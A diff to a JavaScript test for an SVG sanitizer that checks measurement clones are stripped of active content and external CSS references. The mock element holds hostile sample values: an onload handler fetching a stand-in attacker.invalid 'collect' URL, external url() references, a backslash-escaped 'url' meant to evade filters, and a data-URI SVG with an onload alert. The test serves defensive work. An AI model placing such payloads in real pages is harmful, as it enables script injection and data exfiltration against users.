@@ -214,7 +214,8 @@ test("sanitizes SVG measurement clones against active content and external CSS r
   const rect = mockElement("rect", {
     fill: "url(https://attacker.invalid/fill.svg#paint)",
     stroke: "url( '#local-stroke' )",
-    style: "fill:url(#local-fill);filter:url(https://attacker.invalid/filter.svg#blur)",
+    style: "fill:url(#local-fill);color:red",
+    mask: "u\\\\72l(https://attacker.invalid/mask.svg#mask)",
     onload: "fetch('https://attacker.invalid/collect')",
     href: "data:image/svg+xml,<svg onload='alert(1)'/>",
   });
@@ -231,6 +232,7 @@ test("sanitizes SVG measurement clones against active content and external CSS r
     "external-reference",
     "external-style-resource",
     "external-style-resource",
+    "inline-style",
     "stylesheet",
   ].sort());
   assert.equal(root.querySelectorAll("*").some((element) => element.localName === "style"), false);
